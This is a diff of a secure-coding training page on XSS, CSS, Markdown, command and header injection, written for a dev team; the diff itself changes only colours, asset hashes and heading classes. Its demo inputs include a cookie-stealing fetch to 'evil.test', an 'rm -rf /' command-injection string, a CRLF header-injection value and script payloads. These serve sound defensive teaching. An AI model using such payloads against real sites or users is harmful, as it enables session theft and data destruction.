@@ -9,8 +9,8 @@
 <link rel="icon" href="favicon.svg" type="image/svg+xml">
 <link rel="apple-touch-icon" href="apple-touch-icon.png">
 <link rel="manifest" href="site.webmanifest">
-<meta name="theme-color" content="#000000">
-<link rel="stylesheet" href="assets/site.css?v=9ae1fedbc4">
+<meta name="theme-color" content="#f6f5f1">
+<link rel="stylesheet" href="assets/site.css?v=84b7be09b0">
 <script src="assets/consent.js?v=9320b4a322"></script>
 </head>
 <body data-slug="04-xss-and-other-injection">
@@ -61,7 +61,7 @@
 <p class="lede">Section 02 covered SQL. The same bug shows up anywhere data gets run as code: HTML and JavaScript (XSS), CSS, Markdown, shell commands and HTTP headers. The fix always depends on where the data lands.</p>
 <div class="toc"><b>on this page</b><ol>
 <li><a href="#lists">Allowlists vs blocklists</a></li><li><a href="#xss">Cross-site scripting (XSS)</a></li><li><a href="#css">CSS injection</a></li><li><a href="#markup">Markup injection (Markdown, Textile…)</a></li><li><a href="#ajax">Ajax / API response injection</a></li><li><a href="#cmd">Command-line injection</a></li><li><a href="#header">Header injection</a></li></ol></div>
-<h2 id="lists">4.1 Allowlists vs blocklists</h2>
+<h2 class="h-fix" id="lists">4.1 Allowlists vs blocklists</h2>
 <p>Always list what's <b>allowed</b>, not what's forbidden. A blocklist has to predict every attack ever. An allowlist just describes what's normal.</p>
 <ul>
 <li>Require login everywhere by default, then list the few public pages. Not the other way round. Rails: <code>before_action :require_login, except: [:index]</code>.</li>
@@ -72,7 +72,7 @@
 <label for="bl-in">input</label><input id="bl-in" type="text" value="&lt;sc&lt;script&gt;ript&gt;alert(1)&lt;/sc&lt;/script&gt;ript&gt;"/>
 <div class="grid2" style="margin-top:10px"><div class="box"><p class="cap r">blocklist: remove "&lt;script&gt;" / "&lt;/script&gt;" once</p><div class="out" id="bl-a"></div></div><div class="box"><p class="cap g">allowlist: escape everything, allow nothing</p><div class="out" id="bl-b"></div></div></div>
 </div></div>
-<h2 id="xss">4.2 Cross-site scripting (XSS)</h2>
+<h2 class="h-danger" id="xss">4.2 Cross-site scripting (XSS)</h2>
 <p>XSS means an attacker's JavaScript runs on <i>our</i> site in someone else's browser. It can do anything that user can. It's one of the most common web bugs, and it beats CSRF protection too, because the script can read the CSRF token from the page.</p>
 <h3>Entry points</h3>
 <p>Anything a user can influence that ends up on a page: form fields, URL params, filenames, even headers shown in admin. Three kinds:</p>
@@ -206,7 +206,7 @@ el.innerHTML = policy.createHTML(userHtml);   <span class="ok">// allowed</span>
 <li><b>Yahoo! Mail worm (2006)</b>: an email that mailed itself to all your contacts when opened. The filter removed the bad bit once, which rebuilt it.</li>
 <li><b>MySpace "Samy" worm (2005)</b>: a million profiles infected in about 20 hours, using script hidden in CSS.</li>
 </ul>
-<h2 id="css">4.3 CSS injection</h2>
+<h2 class="h-danger" id="css">4.3 CSS injection</h2>
 <p>Letting users paste raw CSS is risky, even though CSS isn't code:</p>
 <ul>
 
@@ -225,7 +225,7 @@ body::after { content: "Session expired. Re-enter password below"; position: fix
 <div class="out" id="css-gen-out" style="margin-top:8px"></div></div>
 </div>
 </div></div>
-<h2 id="markup">4.4 Markup injection (Markdown, Textile, BBCode)</h2>
+<h2 class="h-danger" id="markup">4.4 Markup injection (Markdown, Textile, BBCode)</h2>
 <p>Most Markdown renderers let raw HTML through and turn <code>[x](javascript:…)</code> into a working link. Render the Markdown, <b>then</b> sanitize the HTML.</p>
 <div class="demo"><header><b>sim: Markdown renderer</b><span>mini renderer: **bold**, [links](url), raw HTML</span></header><div class="body">
 <label for="md-in">markdown</label><textarea id="md-in" rows="3">**Hello!** Check out [my site](javascript:fetch('//evil.test?c='+document.cookie)) and &lt;img src=x onerror=alert(1)&gt;</textarea>
@@ -242,7 +242,7 @@ import DOMPurify from "isomorphic-dompurify";
 const html = DOMPurify.sanitize(marked.parse(userMarkdown));   <span class="ok">// render, then sanitize</span></pre>
 </div>
 <div class="rp partial">Use <code>sanitize</code> on Markdown output. Action Text sanitizes for you. Don't enable raw-HTML options in Markdown gems.</div>
-<h2 id="ajax">4.5 Ajax / API response injection</h2>
+<h2 class="h-danger" id="ajax">4.5 Ajax / API response injection</h2>
 <p>XSS sneaks in where templates aren't used: an endpoint that builds HTML by gluing strings, or JS that puts API data into <code>innerHTML</code>.</p>
 <div class="code">
 <pre data-lang="rails"><span class="bad"># hand-built HTML string: no escaping happens here</span>
@@ -263,7 +263,7 @@ li.textContent = (await (await fetch("/api/user")).json()).name;
 list.append(li);</pre>
 </div>
 <div class="rp partial"><code>render json:</code> is safe. <code>render html:</code> with interpolated strings isn't.</div>
-<h2 id="cmd">4.6 Command-line injection</h2>
+<h2 class="h-danger" id="cmd">4.6 Command-line injection</h2>
 <p>Build a shell command as one string and the shell reads <code>;</code>, <code>|</code> and <code>$( )</code> as "run more stuff". <code>photo.jpg; rm -rf /</code> is two commands.</p>
 <p>Fix: <b>skip the shell</b>. Pass the program and its arguments separately.</p>
 <div class="demo"><header><b>sim: thumbnail generator</b><span>how a shell would split the command</span></header><div class="body">
@@ -288,7 +288,7 @@ File.open(path)        <span class="c"># not Kernel#open(path), which runs "| cm
 <div class="rp no"><code>system("convert", name)</code> is safe. <code>system("convert #{name}")</code>, backticks and <code>%x()</code> are not.</div>
 <h3>Sneaky one: <code>Kernel#open</code></h3>
 <p><code>open("| ls")</code> runs <code>ls</code>. So "opening a file" with a user-supplied name can run commands. Ruby 3.3 deprecated this, but plenty of apps still run older Ruby. Use <code>File.open</code>.</p>
-<h2 id="header">4.7 Header injection</h2>
+<h2 class="h-danger" id="header">4.7 Header injection</h2>
 <p>Headers are lines of text. If user input with a line break lands in one, the attacker can add their own headers, or even a whole fake page.</p>
 <div class="demo"><header><b>sim: raw HTTP response</b><span>user input lands in a Location header</span></header><div class="body">
 <label for="hd-in">GET /go?to= (URL-decoded value shown with \r\n visible)</label><input id="hd-in" type="text" value="/home\r\nSet-Cookie: sid=attacker-chosen\r\n\r\n&lt;script&gt;alert(1)&lt;/script&gt;"/>
@@ -322,7 +322,7 @@ const resetUrl = new URL(`/reset?token=${token}`, process.env.APP_BASE_URL);</pr
   </main>
   <footer class="site">Based on the <a href="https://guides.rubyonrails.org/security.html">Ruby on Rails Security Guide</a> (CC BY-SA 4.0), the <a href="https://cheatsheetseries.owasp.org/">OWASP Cheat Sheet Series</a>, the <a href="https://owasp.org/Top10/2025/">OWASP Top 10:2025</a> and <a href="https://infosec.mozilla.org/guidelines/web_security.html">Mozilla's Web Security Guidelines</a>. Written for our dev team; code samples are illustrative.</footer>
 </div>
-<script src="assets/site.js?v=3825cbbd72"></script>
+<script src="assets/site.js?v=534952a2d5"></script>
 <script>
 
 // 7.1 blocklist
